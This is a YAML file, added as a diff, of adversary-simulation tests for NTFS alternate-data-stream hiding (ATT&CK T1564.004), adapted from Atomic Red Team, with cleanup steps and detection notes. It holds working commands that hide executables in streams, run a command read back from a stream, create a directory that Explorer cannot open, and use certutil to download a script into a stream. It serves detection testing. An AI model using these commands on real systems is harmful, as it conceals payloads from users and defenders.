@@ -1,0 +1,313 @@
+attack_technique: T1564.004
+display_name: 'Hide Artifacts: NTFS File Attributes'
+tactics:
+  - stealth
+description: |
+  Adversaries hide data and executables in NTFS alternate data streams, which normal directory listings do not show, and create directories through ::$index_allocation names that tools cannot open. Many built-in Windows programs can write streams.
+defenses:
+  - Sysmon event 15 (FileCreateStreamHash) and alerting on executable content in streams.
+tests:
+  - id: fe9fd663-7fb7-41b3-9263-3f9145faa704
+    name: Alternate data streams written by ten Windows binaries
+    description: 'Writes data into alternate data streams of a file with ten built-in programs attackers use for it:
+      type, extrac32, findstr, certutil, makecab, print, reg export, regedit, expand and esentutl.'
+    source:
+      type: art
+      art_guid: 8822c3b0-d9f9-4daf-a043-49f4602364f4
+      art_name: Alternate Data Streams (ADS)
+      changes: ART's command points at files that are not there (C:\temp\evil.exe, a TeamViewer log, procexp.cab,
+        autoruns.exe, a WebDAV share and an Evilreg key), so most of its lines fail; this test creates every file
+        and key it needs in its own folder and runs each LOLBin against them, writing to alternate data streams of
+        file.txt; certutil downloads ART's test.ps1 from a fixed commit; success checks the streams were written;
+        cleanup removes the folder, the registry key and certutil's cache entry, and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      download_url:
+        description: File certutil downloads into a stream.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1564.004/src/test.ps1
+    execute:
+      shell: cmd
+      command: |
+        set d=%TEMP%\simtest-T1564.004-ads
+        mkdir "%d%" 2>nul
+        copy /y %windir%\System32\calc.exe "%d%\tool.exe" >nul || exit /b 1
+        echo SimTest ADS host > "%d%\file.txt"
+        echo SimTest ADS host > "%d%\cabtest.txt"
+        reg add HKCU\Software\SimTestT1564004 /v Test /d SimTest /f >nul
+        makecab "%d%\tool.exe" "%d%\tool.cab" >nul
+        type "%d%\tool.exe" > "%d%\file.txt:evil.exe"
+        extrac32 /Y "%d%\tool.cab" "%d%\file.txt:procexp.exe"
+        findstr /V /L SimTestNoMatch "%d%\tool.exe" > "%d%\file.txt:procexp2.exe"
+        certutil.exe -urlcache -split -f #{download_url} "%d%\file.txt:ttt" >nul
+        makecab "%d%\tool.exe" "%d%\cabtest.txt:autoruns.cab" >nul
+        print /D:"%d%\file.txt:autoruns.exe" "%d%\tool.exe" >nul
+        reg export HKCU\Software\SimTestT1564004 "%d%\file.txt:evilreg.reg" /y >nul
+        regedit /E "%d%\file.txt:regfile.reg" HKEY_CURRENT_USER\Software\SimTestT1564004
+        expand "%d%\tool.cab" "%d%\file.txt:file.bat" >nul
+        esentutl.exe /y "%d%\tool.exe" /d "%d%\file.txt:autoruns2.exe" /o >nul
+        powershell -NoProfile -Command "$n = @(Get-Item \"%d%\file.txt\" -Stream * | Where-Object Stream -ne ':$DATA').Count; Write-Output \"$n streams written\"; if ($n -lt 5) { exit 1 } else { exit 0 }" || exit /b 1
+    success_criteria: The programs write data into the file's alternate streams.
+    cleanup:
+      shell: cmd
+      command: |
+        rmdir /s /q "%TEMP%\simtest-T1564.004-ads" >nul 2>&1
+        reg delete HKCU\Software\SimTestT1564004 /f >nul 2>&1
+        certutil -urlcache #{download_url} delete >nul 2>&1
+        exit /b 0
+      verify: |
+        if exist "%TEMP%\simtest-T1564.004-ads" exit /b 1
+        reg query HKCU\Software\SimTestT1564004 >nul 2>&1 && exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Writes to NTFS alternate data streams (file.txt:name) by type, extrac32, findstr, certutil, makecab,
+        print, reg export, regedit, expand, esentutl, cmd and Set-Content -Stream (Sysmon 15 FileCreateStreamHash);
+        executables stored in streams; directories created through ::$index_allocation, which Explorer and dir cannot
+        open.
+      false_positives: Browsers add Zone.Identifier streams to downloads and some backup tools use streams; executable
+        content in streams and these LOLBins writing streams are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.004/T1564.004.yaml
+
+  - id: b755e655-ab80-4eff-8634-7c742639fe7d
+    name: cmd.exe stored in a desktop.ini alternate data stream
+    description: Copies cmd.exe into an alternate data stream named desktop.ini on a desktop.ini file in C:\Users\Public\Libraries\yanki,
+      a technique seen in real intrusions.
+    source:
+      type: art
+      art_guid: 2ab75061-f5d5-4c1a-b666-ba2a50df5b02
+      art_name: Store file in Alternate Data Stream (ADS)
+      changes: The folder must not exist beforehand and is removed in cleanup (ART leaves it); success checks the
+        stream holds an executable; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      payload_path:
+        description: File to hide.
+        type: string
+        default: c:\windows\system32\cmd.exe
+      ads_file_path:
+        description: File that carries the stream.
+        type: string
+        default: C:\Users\Public\Libraries\yanki\desktop.ini
+      ads_name:
+        description: Stream name.
+        type: string
+        default: desktop.ini
+    dependencies:
+      - check: if (Test-Path (Split-Path "#{ads_file_path}")) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The folder for the carrier file does not exist
+    execute:
+      shell: powershell
+      command: |
+        $d = Split-Path "#{ads_file_path}"
+        New-Item -ItemType Directory -Force -Path $d | Out-Null
+        $p = Start-Process -FilePath "$env:comspec" -ArgumentList "/c,type,#{payload_path},>,`"#{ads_file_path}:#{ads_name}`"" -Wait -PassThru -WindowStyle Hidden
+        $s = Get-Item "#{ads_file_path}" -Stream "#{ads_name}" -ErrorAction SilentlyContinue
+        if (-not $s -or $s.Length -lt 1000) { exit 1 }
+        exit 0
+    success_criteria: cmd.exe is stored in the stream.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item (Split-Path "#{ads_file_path}") -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path (Split-Path "#{ads_file_path}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to NTFS alternate data streams (file.txt:name) by type, extrac32, findstr, certutil, makecab,
+        print, reg export, regedit, expand, esentutl, cmd and Set-Content -Stream (Sysmon 15 FileCreateStreamHash);
+        executables stored in streams; directories created through ::$index_allocation, which Explorer and dir cannot
+        open.
+      false_positives: Browsers add Zone.Identifier streams to downloads and some backup tools use streams; executable
+        content in streams and these LOLBins writing streams are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.004/T1564.004.yaml
+
+  - id: 9575d874-61a8-47d7-9904-cd561261090c
+    name: Command stored in and run from an alternate data stream (cmd)
+    description: Writes a command into an alternate data stream with echo and runs it with for /f, reading the command
+      back out of the stream.
+    source:
+      type: art
+      art_guid: 17e7637a-ddaf-4a82-8622-377e20de8fdb
+      art_name: Create ADS command prompt
+      changes: ART's %i only works typed at a prompt; the script uses %%i; success checks the command from the stream
+        ran; cleanup removes the file and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_name:
+        description: File that carries the stream.
+        type: string
+        default: '%TEMP%\simtest-T1564.004_has_ads_cmd.txt'
+      ads_filename:
+        description: Stream name.
+        type: string
+        default: adstest.txt
+    execute:
+      shell: cmd
+      command: |
+        echo cmd /c echo "Shell code execution."> #{file_name}:#{ads_filename}
+        for /f "usebackq delims=?" %%i in (#{file_name}:#{ads_filename}) do %%i > "%TEMP%\simtest-T1564.004-out.txt"
+        type "%TEMP%\simtest-T1564.004-out.txt"
+        findstr /c:"Shell code execution" "%TEMP%\simtest-T1564.004-out.txt" >nul || exit /b 1
+    success_criteria: The command in the stream runs.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{file_name}" >nul 2>&1
+        del /q "%TEMP%\simtest-T1564.004-out.txt" >nul 2>&1
+      verify: |
+        if exist "#{file_name}" exit /b 1
+        if exist "%TEMP%\simtest-T1564.004-out.txt" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Writes to NTFS alternate data streams (file.txt:name) by type, extrac32, findstr, certutil, makecab,
+        print, reg export, regedit, expand, esentutl, cmd and Set-Content -Stream (Sysmon 15 FileCreateStreamHash);
+        executables stored in streams; directories created through ::$index_allocation, which Explorer and dir cannot
+        open.
+      false_positives: Browsers add Zone.Identifier streams to downloads and some backup tools use streams; executable
+        content in streams and these LOLBins writing streams are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.004/T1564.004.yaml
+
+  - id: 91b248fd-aabd-43ff-84e0-33fe36b484dc
+    name: Alternate data streams written with Set-Content -Stream
+    description: Writes alternate data streams with PowerShell's Set-Content -Stream, on files and on a directory.
+    source:
+      type: art
+      art_guid: 0045ea16-ed3c-4d4c-a9ee-15e44d1560d1
+      art_name: Create ADS PowerShell
+      changes: ART also writes test.txt and a stream on whatever directory the test runs in; here everything happens
+        in the test's own folder, removed in cleanup; success checks the streams exist; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_name:
+        description: File that carries a stream (in the test folder).
+        type: string
+        default: simtest-T1564.004_has_ads_powershell.txt
+      ads_filename:
+        description: Stream name.
+        type: string
+        default: adstest.txt
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1564.004-ps"
+        New-Item -ItemType Directory -Path $d -Force | Out-Null
+        Push-Location $d
+        "test" > "#{file_name}"
+        Set-Content -Path test.txt -Stream #{ads_filename} -Value "test"
+        Set-Content -Path "#{file_name}" -Stream #{ads_filename} -Value "test2"
+        Set-Content -Path . -Stream #{ads_filename} -Value "test3"
+        Pop-Location
+        if (-not (Get-Item "$d\#{file_name}" -Stream #{ads_filename} -ErrorAction SilentlyContinue) -or -not (Get-Item $d -Stream #{ads_filename} -ErrorAction SilentlyContinue)) { exit 1 }
+        exit 0
+    success_criteria: The streams are written.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-T1564.004-ps" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1564.004-ps")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to NTFS alternate data streams (file.txt:name) by type, extrac32, findstr, certutil, makecab,
+        print, reg export, regedit, expand, esentutl, cmd and Set-Content -Stream (Sysmon 15 FileCreateStreamHash);
+        executables stored in streams; directories created through ::$index_allocation, which Explorer and dir cannot
+        open.
+      false_positives: Browsers add Zone.Identifier streams to downloads and some backup tools use streams; executable
+        content in streams and these LOLBins writing streams are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.004/T1564.004.yaml
+
+  - id: 649e9368-a87a-4785-965a-9f713357d8c9
+    name: Directory hidden with the ::$index_allocation stream name
+    description: Creates a directory through its ::$index_allocation stream name (here ...$.......), which Explorer
+      and dir cannot open normally, and writes a file into it.
+    source:
+      type: art
+      art_guid: 3e6791e7-232c-481c-a680-a52f86b83fdf
+      art_name: Create Hidden Directory via $index_allocation
+      changes: Success checks the file can be read back through the same path; cleanup removes the directory through
+        the same path and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      folder_name:
+        description: Directory to create.
+        type: string
+        default: '%TEMP%\...$.......::$index_allocation'
+      hidden_filename:
+        description: File to write into it.
+        type: string
+        default: secrets.txt
+    execute:
+      shell: cmd
+      command: |
+        md "#{folder_name}" || exit /b 1
+        echo too many secrets > "#{folder_name}\#{hidden_filename}"
+        type "#{folder_name}\#{hidden_filename}" | findstr /c:"too many secrets" >nul || exit /b 1
+    success_criteria: The hidden directory holds the file.
+    cleanup:
+      shell: cmd
+      command: |
+        rmdir /S /Q "#{folder_name}" >nul 2>&1
+        exit /b 0
+      verify: |
+        dir "#{folder_name}" >nul 2>&1 && exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Writes to NTFS alternate data streams (file.txt:name) by type, extrac32, findstr, certutil, makecab,
+        print, reg export, regedit, expand, esentutl, cmd and Set-Content -Stream (Sysmon 15 FileCreateStreamHash);
+        executables stored in streams; directories created through ::$index_allocation, which Explorer and dir cannot
+        open.
+      false_positives: Browsers add Zone.Identifier streams to downloads and some backup tools use streams; executable
+        content in streams and these LOLBins writing streams are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1564/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1564.004/T1564.004.yaml
